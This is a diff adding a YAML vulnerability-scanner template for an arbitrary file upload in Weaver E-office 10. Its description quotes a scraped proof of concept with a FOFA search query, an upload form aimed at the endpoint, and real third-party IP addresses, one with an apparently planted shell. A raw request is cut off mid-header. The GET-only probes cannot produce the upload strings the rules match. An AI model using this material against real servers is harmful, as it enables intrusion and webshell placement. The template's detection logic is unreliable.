@@ -1,0 +1,94 @@
+Id:
+VulnIde: 'vuln-Tss-4558'
+Name: '泛微 E-office 10 OfficeServer 任意文件上传'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/eoffice10/version.json'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/eoffice10/server/public/iWebOffice2015/OfficeServer.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      upload success
+      上传成功
+      save path
+      文件上传成功
+      shell.jpg
+      /scripts/
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】泛微 E-office 10 OfficeServer 任意文件上传
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cp%3E新版又把漏洞更新回来了，新版基本都存在%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3Efofa : "eoffice10/client/web/login"%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E版本号：%3Ca href="http://118.178.195.208:8010/eoffice10/version.json" target="_blank"%3Ehttp://118.178.195.208:8010/eoffice10/version.json%3C/a%3E%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3E<form method='post' action='http://118.178.195.208:8010/eoffice10/server/public/iWebOffice2015/OfficeServer.php' enctype="multipart/form-data" > 
+  <input type="file" name="FileData"/></br></br>
+  <input type="text" name="FormData" value="1"/></br></br>
+  <button type=submit value="上传">上传</button> </form>%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3Eshell %3Ca href="http://14.117.185.102:8010/eoffice10/server/public/iWebOffice2015/Document/test.php" target="_blank"%3Ehttp://14.117.185.102:8010/eoffice10/server/public/iWebOffice2015/Document/test.php%3C/a%3E%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3EPOST /eoffice10/server/public/iWebOffice2015/OfficeServer.php HTTP/1.1
+  Host: 14.117.185.102:8010
+  Content-Length: 378
+  Cache-Control: max-age=0
+  Upgrade-Insecure-Requests: 1
+  Origin: null
+  Content-
+  
+  【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+  【语料来源】xsssql（xsssql/aid-4674）
+Solution: |-
+  上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=104674
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微 E-office 10 OfficeServer 任意文件上传
+    Description: |
+      【语料描述】泛微 E-office 10 OfficeServer 任意文件上传
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cp%3E新版又把漏洞更新回来了，新版基本都存在%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3Efofa : "eoffice10/client/web/login"%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E版本号：%3Ca href="http://118.178.195.208:8010/eoffice10/version.json" target="_blank"%3Ehttp://118.178.195.208:8010/eoffice10/version.json%3C/a%3E%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3E<form method='post' action='http://118.178.195.208:8010/eoffice10/server/public/iWebOffice2015/OfficeServer.php' enctype="multipart/form-data" > 
+      <input type="file" name="FileData"/></br></br>
+      <input type="text" name="FormData" value="1"/></br></br>
+      <button type=submit value="上传">上传</button> </form>%3C/pre%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3Eshell %3Ca href="http://14.117.185.102:8010/eoffice10/server/public/iWebOffice2015/Document/test.php" target="_blank"%3Ehttp://14.117.185.102:8010/eoffice10/server/public/iWebOffice2015/Document/test.php%3C/a%3E%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3EPOST /eoffice10/server/public/iWebOffice2015/OfficeServer.php HTTP/1.1
+      Host: 14.117.185.102:8010
+      Content-Length: 378
+      Cache-Control: max-age=0
+      Upgrade-Insecure-Requests: 1
+      Origin: null
+      Content-
+      
+      【判定依据】上传请求返回成功特征即判定（后续需人工确认落盘路径）。
+      【语料来源】xsssql（xsssql/aid-4674）
+    Solution: |
+      上传文件重命名并隔离存储，校验类型/内容白名单，上传目录禁止执行权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Upload (xsssql aid-4674)
+    Description: |
+      [Corpus] Arbitrary File Upload in the component described by the article (aid-4674). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Rename and isolate uploaded files, validate type/content against an allowlist, and disable execution on upload directories.
+    AffectedProducts: ""
